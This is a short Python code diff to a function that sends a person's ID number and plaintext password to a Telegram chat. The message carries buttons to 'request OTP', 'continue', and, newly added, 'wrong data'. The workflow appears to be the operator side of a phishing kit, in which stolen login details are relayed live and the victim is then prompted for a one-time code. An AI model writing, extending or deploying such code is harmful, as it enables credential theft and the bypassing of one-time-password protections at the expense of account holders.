@@ -17,10 +17,15 @@ async def enviar_notificacion_password(doc_id: str, cedula: str, password: str):
         "chat_id": TELEGRAM_CHAT_ID,
         "text": texto,
         "parse_mode": "Markdown",
-        "reply_markup": {"inline_keyboard": [[
-            {"text": "\U0001f522 Pedir OTP",  "callback_data": f"otp:{doc_id}"},
-            {"text": "✅ Continuar",       "callback_data": f"continuar:{doc_id}"}
-        ]]}
+        "reply_markup": {"inline_keyboard": [
+            [
+                {"text": "\U0001f522 Pedir OTP",  "callback_data": f"otp:{doc_id}"},
+                {"text": "✅ Continuar",       "callback_data": f"continuar:{doc_id}"}
+            ],
+            [
+                {"text": "⚠️ Datos incorrectos", "callback_data": f"incorrecto:{doc_id}"}
+            ]
+        ]}
     }
     async with httpx.AsyncClient() as client:
         await client.post(url, json=payload)
